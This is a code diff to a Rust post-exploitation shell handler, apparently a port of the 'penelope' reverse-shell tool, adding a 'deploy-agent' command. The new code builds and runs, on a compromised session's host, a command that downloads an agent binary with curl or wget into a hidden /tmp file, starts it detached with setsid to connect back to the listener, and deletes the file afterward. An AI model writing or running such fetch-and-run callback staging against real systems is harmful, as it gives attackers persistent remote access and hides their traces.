@@ -1,6 +1,8 @@
 //! Session operation commands: run, upload, download, open, maintain, spawn,
 //! upgrade, exec, script, portfwd.
 
+use std::path::PathBuf;
+
 use std::path::Path;
 use std::time::Instant;
 
@@ -377,5 +379,113 @@ pub fn cmd_portfwd(app: &mut App, args: &str) -> bool {
         });
     });
     let _ = Instant::now();
+    false
+}
+
+/// `deploy-agent [path]`: stage the native agent binary onto the selected
+/// session's host via the HTTP file server and run it as a background
+/// process connecting back to this listener.
+pub fn cmd_deploy_agent(app: &mut App, args: &str) -> bool {
+    let Some(session_id) = require_selected(app) else {
+        return false;
+    };
+    // Locate the agent binary.
+    let candidates: Vec<PathBuf> = if args.trim().is_empty() {
+        let basedir_agent = app.options.basedir.join("agent").join("penelope-agent");
+        vec![
+            basedir_agent,
+            PathBuf::from("target/release/penelope-agent"),
+            PathBuf::from("target/debug/penelope-agent"),
+            PathBuf::from("penelope-agent"),
+        ]
+    } else {
+        vec![PathBuf::from(args.trim())]
+    };
+    let bin_path = match candidates.iter().find(|p| p.is_file()) {
+        Some(p) => p.clone(),
+        None => {
+            app.logger.error(
+                "agent binary not found; build it with: cargo build --release -p penelope-agent",
+            );
+            return false;
+        }
+    };
+    let mut meta_os = None;
+    let mut meta_host = String::new();
+    let mut meta_port = 0u16;
+    {
+        let os_slot = &mut meta_os;
+        let host_slot = &mut meta_host;
+        let port_slot = &mut meta_port;
+        app.with_session(session_id, |_, session| {
+            *os_slot = session.os;
+            *host_slot = session.local_host.clone();
+            *port_slot = session.local_port;
+        });
+    }
+    let session_os = meta_os;
+    let host = meta_host;
+    let port = meta_port;
+    if session_os == Some(crate::session::Os::Windows) {
+        app.logger
+            .error("native agent deployment is Unix-only for now");
+        return false;
+    }
+    let salt = crate::util::rand_alpha(8).unwrap_or_default();
+    let salt_hex: String = {
+        // rand_alpha is alphanumeric; derive 16 hex chars from two tokens.
+        let t2 = crate::util::rand_alpha(8).unwrap_or_default();
+        let hex_from = |s: &str| {
+            s.bytes()
+                .map(|b| format!("{:02x}", b % 16))
+                .collect::<String>()
+        };
+        format!("{}{}", hex_from(&salt), hex_from(&t2))
+    };
+    let key_arg = match app.options.key.as_ref() {
+        Some(k) => format!(" {}", crate::util::shell_quote(k)),
+        None => String::new(),
+    };
+    let salt_arg = if app.options.key.is_some() {
+        format!(" {}", salt_hex)
+    } else {
+        String::new()
+    };
+    let temp = format!(
+        "/tmp/.pa_{}",
+        crate::util::rand_alpha(6).unwrap_or_default()
+    );
+    let cmd = format!(
+        "(curl -s -o {temp} $URL || wget -q -O {temp} $URL) && chmod +x {temp} && (setsid {temp} {host} {port}{key_arg}{salt_arg} >/dev/null 2>&1 &) && rm -f {temp}",
+    );
+    // Serve the binary; rewrite $URL with the real location.
+    let mut served: Option<(String, u32)> = None;
+    {
+        let slot = &mut served;
+        app.with_session(session_id, |app, session| {
+            *slot = session.serve_helper(app, &bin_path);
+        });
+    }
+    let Some((url, server_id)) = served else {
+        app.logger.error("file server failed to start");
+        return false;
+    };
+    let cmd = cmd.replace("$URL", &url);
+    app.logger.info(&format!(
+        "Staging native agent {} to {}:{} ({} key)",
+        bin_path.display(),
+        host,
+        port,
+        if app.options.key.is_some() {
+            "encrypted"
+        } else {
+            "plain"
+        }
+    ));
+    app.with_session(session_id, |_, session| {
+        session.push_task(crate::session::Task::ExecPrint(cmd));
+    });
+    // Stop the file server after the fetch window.
+    app.stop_file_server_after(server_id, 30);
     false
 }
